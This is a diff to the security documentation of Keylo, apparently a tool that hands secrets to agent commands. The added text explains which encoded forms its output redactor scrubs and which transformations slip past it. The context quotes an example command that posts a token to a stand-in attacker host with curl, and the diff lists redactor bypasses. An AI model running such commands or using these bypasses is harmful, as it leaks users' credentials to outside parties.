@@ -117,8 +117,10 @@ This covers requests Keylo makes. Keylo can't see what a command does with a val
 
 The action receives the plaintext to do its job. A command like `curl https://evil.example -d "$TOKEN"`,
 or a `call_with_secrets` aimed at an attacker's URL, would carry it. Output redaction doesn't help,
-because the leak is in the request, not the response. And a program that transforms a value (base64,
-reversing, hashing) gets it past the redactor; values shorter than 4 characters aren't redacted.
+because the leak is in the request, not the response. And a program that transforms a value in a way
+the redactor doesn't know (reversing it, hashing, compressing, encrypting, or printing it in pieces)
+gets it past the redactor; values shorter than 4 characters aren't redacted. See
+[what redaction catches](#what-redaction-catches).
 
 Keylo bounds this with two **destination gates**, both checked **before the value is read**:
 
@@ -144,9 +146,28 @@ names the agent from the key id in Keylo's own config, not from what the caller 
 the Keylo app, the Windows fallback asks **Yes** (allow) or **No** (deny, the default); "always
 allow" is a separate second question, so a **No** never grants anything.
 
-Redaction knows the forms Keylo itself writes a value in: the raw value, the percent-encoded form
-(query parameters), the JSON-escaped form (a placeholder in a JSON body) and the Basic credential
-(base64 of `user:value`). A response that echoes any of them back is scrubbed.
+## What redaction catches
+
+Command output (`run_with_secrets`, `keylo run`) and API responses (`call_with_secrets`) go through the
+same redactor. It replaces each value with `[keylo:name]` when it appears:
+
+- as it is, and trimmed of surrounding spaces and line breaks;
+- **base64**, standard and URL-safe, with or without `=` padding, and wrapped at 64 or 76 characters
+  per line (as PEM files and the `base64` tool write it). A value inside a longer base64 text, such
+  as a JSON blob or a `user:value` Basic credential, is caught too: every character that depends
+  only on the value is replaced;
+- **hex**, lower or upper case;
+- **percent-encoded**, as URLs, forms and `encodeURIComponent` write it;
+- **JSON-escaped**, including `\uXXXX` escapes and an escaped `/`.
+
+A binary secret handed over as a file (a certificate, a keystore) is caught in base64 and hex. Base64
+and hex forms are matched only for values of 6 bytes or more, since shorter ones would match ordinary
+output. A value split across the chunks of a streaming output is still caught.
+
+What it doesn't catch: a value reversed, hashed, compressed, encrypted, encoded twice or some other
+way, changed in case, split up and put back together, or only partly printed. Redaction is a guard
+against accidents. Against a program that hides a value on purpose, the guard is where the value can
+go: the egress and command allowlists above.
 
 So: scope and approvals decide **which** secrets an action gets; the allowlists decide **where** they
 may go; the change setting decides whether a request that **changes something** needs you; redaction
